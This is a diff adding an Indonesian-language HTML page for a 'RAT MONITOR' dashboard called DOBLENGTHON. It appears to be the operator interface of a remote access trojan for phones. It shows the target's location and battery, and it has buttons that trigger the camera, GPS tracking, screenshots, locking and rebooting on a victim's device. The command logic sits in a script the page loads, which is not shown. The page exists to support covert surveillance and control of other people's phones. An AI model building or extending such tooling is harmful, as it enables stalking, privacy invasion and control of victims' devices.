@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DOBLENGTHON — RAT MONITOR</title>
+    <link rel="stylesheet" href="monitor-style.css">
+</head>
+<body>
+    <div class="container">
+        <h1>☠️ DOBLENGTHON — RAT MONITOR</h1>
+        <div class="status" id="status">🟢 ONLINE</div>
+        
+        <div class="stats">
+            <div class="stat-card"><h3>📱 TARGET</h3><p id="targetStatus">Menunggu...</p></div>
+            <div class="stat-card"><h3>📍 LOKASI</h3><p id="locationStatus">-</p></div>
+            <div class="stat-card"><h3>🔋 BATREI</h3><p id="batteryStatus">-</p></div>
+            <div class="stat-card"><h3>📡 STATUS</h3><p id="connectionStatus">🟡 Menunggu</p></div>
+        </div>
+
+        <div class="controls">
+            <h2>🎮 KONTROL TARGET</h2>
+            <div class="control-grid">
+                <button onclick="sendCommand('sound')">🔊 SUARA</button>
+                <button onclick="sendCommand('wallpaper')">🖼️ WALLPAPER</button>
+                <button onclick="sendCommand('lock')">🔒 LOCK</button>
+                <button onclick="sendCommand('vibrate')">📳 GETAR</button>
+                <button onclick="sendCommand('flash')">💡 FLASH</button>
+                <button onclick="sendCommand('reboot')" class="danger">🔄 REBOOT</button>
+                <button onclick="sendCommand('camera')">📸 CAMERA</button>
+                <button onclick="sendCommand('location')">📍 GPS</button>
+                <button onclick="sendCommand('screenshot')">📸 SCREENSHOT</button>
+            </div>
+            <div class="command-status" id="commandStatus">⚡ Siap</div>
+        </div>
+
+        <div class="logs">
+            <h2>📜 ACTIVITY LOG</h2>
+            <div id="logContainer">
+                <div class="log-entry">🕸️ RAT MONITOR started...</div>
+            </div>
+        </div>
+
+        <div class="footer">
+            <span>☠️ DOBLENGTHON — v4.0</span>
+            <span>🔐 1x IZIN — SEMUA AKTIF!</span>
+        </div>
+    </div>
+    <script src="monitor-script.js"></script>
+</body>
+</html>
